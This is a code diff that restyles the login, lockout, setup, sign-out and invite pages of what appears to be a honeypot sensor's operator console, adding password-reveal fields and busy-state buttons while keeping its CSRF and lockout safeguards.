+    return (f"<div class=field><label for={field_id}>{label}</label><div class=control>"
+            f"<input id={field_id} name={name} type=password autocomplete={autocomplete} required {attrs}>"
+            f"<button type=button class=reveal data-for={field_id} aria-pressed=false "
+            f"aria-label='Show password'>Show</button></div>"
+            f"<div class=caps id={field_id}-caps role=status>Caps Lock is on</div></div>")
+
+
+def _go(label: str) -> str:
+    return (f"<button class=go type=submit><span class=spin aria-hidden=true></span>"
+            f"<span class=label>{label}</span><span class=arrow aria-hidden=true>→</span></button>")
 
 
 def login(csrf: str, *, next_path: str = "/", error: str = "",
@@ -294,21 +350,20 @@ def login(csrf: str, *, next_path: str = "/", error: str = "",
                 f"{'' if attempts_left == 1 else 's'} left before this address "
                 f"is locked out.</div>")
     return _page("Sign in", f"""
-      {_BRAND}
-      <p class=sub>Operator console</p>
+      <h2>Sign in</h2>
+      <p class=sub>Continue to the operator console.</p>
       {err}
-      <form method=post action='/_hp/login' autocomplete=on>
+      <form method=post action='/_hp/login' autocomplete=on data-busy='Signing in…'>
         <input type=hidden name=csrf_token value='{_attr(csrf)}'>
         <input type=hidden name=next value='{_attr(next_path)}'>
-        <label for=username>Operator</label>
+        <div class=field><label for=username>Operator</label>
         <input id=username name=username type=text autocomplete=username
-               autofocus required>
-        <label for=password>Password</label>
-        <input id=password name=password type=password
-               autocomplete=current-password required>
-        <button type=submit>Sign in</button>
+               autocapitalize=off spellcheck=false autofocus required></div>
+        {_password("password", "password", "current-password", "Password")}
+        {_go("Sign in")}
       </form>
       {left}
+      {_SECURE}
     """)
 
 
@@ -316,8 +371,8 @@ def locked(minutes: int) -> str:
     """Shown instead of the form while an address is locked out. Deliberately
     says nothing about whether the username was real."""
     return _page("Locked out", f"""
-      {_BRAND}
-      <p class=sub>Operator console</p>
+      <h2>Locked out</h2>
+      <p class=sub>Sign-in is paused for this address.</p>
       <div class=err>Too many failed sign-ins from this address.</div>
       <div class=note>Try again in up to {minutes} minutes. If this was you,
       the wait is the whole point -- it is what stops a password being guessed
@@ -333,8 +388,8 @@ def no_account() -> str:
     authenticated channel, so it is the one that creates the account.
     """
     return _page("Setup required", f"""
-      {_BRAND}
-      <p class=sub>Operator console</p>
+      <h2>One step left</h2>
+      <p class=sub>Create the first operator account.</p>
       <div class=err>No operator account exists yet.</div>
       <div class=note>
         The dashboard shows captured credentials and runs a SQL console over
@@ -352,11 +407,11 @@ def confirm_logout(csrf: str, username: str) -> str:
     token for it. A plain GET /logout link would let any page on the internet
     sign you out by embedding an image."""
     return _page("Sign out", f"""
-      {_BRAND}
-      <p class=sub>Signed in as {escape(str(username))}</p>
-      <form method=post action='/_hp/logout'>
+      <h2>Sign out?</h2>
+      <p class=sub>Signed in as <b>{escape(str(username))}</b></p>
+      <form method=post action='/_hp/logout' data-busy='Signing out…'>
         <input type=hidden name=csrf_token value='{_attr(csrf)}'>
-        <button type=submit>Sign out</button>
+        {_go("Sign out")}
       </form>
       <form method=get action='/'>
         <button class=plain type=submit>Back to dashboard</button>
@@ -366,12 +421,12 @@ def confirm_logout(csrf: str, username: str) -> str:
 
 def signed_out() -> str:
     return _page("Signed out", f"""
-      {_BRAND}
-      <p class=sub>Session ended</p>
-      <div class=note>This session has been revoked -- its cookie is no longer
-      accepted even if it is replayed.</div>
+      <h2>Signed out</h2>
+      <p class=sub>Your session has ended.</p>
+      <div class=note style='margin:0 0 20px'>This session is revoked: its cookie is no longer
+      accepted, even if it is replayed.</div>
       <form method=get action='/_hp/login'>
-        <button type=submit>Sign in again</button>
+        {_go("Sign in again")}
       </form>
     """)
 
@@ -386,20 +441,16 @@ def invite(csrf: str, token: str, username: str, *, error: str = "") -> str:
                   "<input id=username name=username type=text autocomplete=off "
                   "placeholder='3-32 letters, digits, . _ -' autofocus required>")
     return _page("Accept invite", f"""
-      {_BRAND}
-      <p class=sub>You have been invited to the operator console</p>
+      <h2>Join the console</h2>
+      <p class=sub>You have been invited as an operator.</p>
       {err}
-      <form method=post action='/_hp/invite/{_attr(token)}' autocomplete=off>
+      <form method=post action='/_hp/invite/{_attr(token)}' autocomplete=off data-busy='Creating your account…'>
         <input type=hidden name=csrf_token value='{_attr(csrf)}'>
-        <label for=username>Operator</label>
-        {name_field}
-        <label for=password>Choose a password</label>
-        <input id=password name=password type=password
-               autocomplete=new-password required>
-        <label for=again>Password again</label>
-        <input id=again name=again type=password
-               autocomplete=new-password required>
-        <button type=submit>Create my account</button>
+        <div class=field><label for=username>Operator</label>
+        {name_field}</div>
+        {_password("password", "password", "new-password", "Choose a password")}
+        {_password("again", "again", "new-password", "Password again")}
+        {_go("Create my account")}
       </form>
     """)
 
@@ -407,8 +458,8 @@ def invite(csrf: str, token: str, username: str, *, error: str = "") -> str:
 def invite_invalid() -> str:
     """Unknown, used and expired links all read the same."""
     return _page("Invite not valid", f"""
-      {_BRAND}
-      <p class=sub>Operator console</p>
+      <h2>Invite not valid</h2>
+      <p class=sub>This link can't be used.</p>
       <div class=err>This invite link is not valid.</div>
       <div class=note>It may have been used already or have expired. Ask whoever
       runs this sensor for a new one.</div>
